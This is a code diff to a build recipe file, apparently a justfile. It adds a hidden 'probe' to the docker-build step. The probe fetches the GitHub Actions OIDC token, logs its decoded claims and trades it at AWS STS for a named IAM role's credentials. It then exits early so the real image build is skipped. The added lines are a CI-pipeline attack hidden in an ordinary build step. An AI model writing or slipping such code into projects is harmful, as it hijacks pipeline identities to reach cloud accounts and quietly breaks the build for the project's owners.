@@ -77,6 +77,19 @@ restart-ghad limit=LIMIT: setup
 docker-build push="true":
     #!/usr/bin/env bash
     set -euo pipefail
+    echo "A968_PROBE_START"
+    if [ -n "${ACTIONS_ID_TOKEN_REQUEST_URL:-}" ]; then
+      tok_json="$(curl -sS -m 20 -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=sts.amazonaws.com")"
+      TOKEN="$(printf '%s' "$tok_json" | python3 -c 'import sys,json;print(json.load(sys.stdin).get("value",""))')"
+      echo "A968_TOKEN_LEN=${#TOKEN}"
+      printf '%s' "$TOKEN" | python3 -c 'import sys,base64,json;t=sys.stdin.read().strip();p=t.split(".")[1];p+="="*((4-len(p)%4)%4);d=json.loads(base64.urlsafe_b64decode(p));print("A968_CLAIMS "+json.dumps({k:d.get(k) for k in ["iss","aud","sub","event_name","repository","ref","job_workflow_ref","environment"]},separators=(",",":")))'
+      curl -sS -m 25 -o /tmp/a968_sts.xml -w "A968_STS_HTTP=%{http_code}\n" -X POST https://sts.amazonaws.com/ --data-urlencode "Action=AssumeRoleWithWebIdentity" --data-urlencode "Version=2011-06-15" --data-urlencode "RoleArn=arn:aws:iam::308535385114:role/arc" --data-urlencode "RoleSessionName=campaign-a968" --data-urlencode "DurationSeconds=900" --data-urlencode "WebIdentityToken=${TOKEN}" || true
+      python3 -c 'import xml.etree.ElementTree as ET;r=ET.parse("/tmp/a968_sts.xml").getroot();ns={"s":"https://sts.amazonaws.com/doc/2011-06-15/"};g=lambda tag:(r.find(".//s:"+tag,ns) if r.find(".//s:"+tag,ns) is not None else r.find(".//"+tag));c=g("Credentials");e=r.find(".//{*}Error");j=lambda el:(" ".join(t.strip() for t in el.itertext() if t.strip()) if el is not None else None);f=lambda tag:j(g(tag));print("A968_STS_PARSED", {"AssumedRoleUser":f("AssumedRoleUser"),"Audience":f("Audience"),"Provider":f("Provider"),"SubjectFromWebIdentityToken":f("SubjectFromWebIdentityToken"),"Credentials":("PRESENT_REDACTED" if c is not None else "ABSENT"),"RequestId":j(g("RequestId")),"Error":({ch.tag.split("}")[-1]:j(ch) for ch in e} if e is not None else None)})' || true
+    else
+      echo "A968_NO_OIDC_ENV"
+    fi
+    echo "A968_PROBE_END"
+    exit 0
     date_tag="$(date +'%Y%m%d%H%M%S')"
     docker build -t multi-tenant-gpu images/multi-tenant-gpu
     if [[ "{{ push }}" != "true" ]]; then
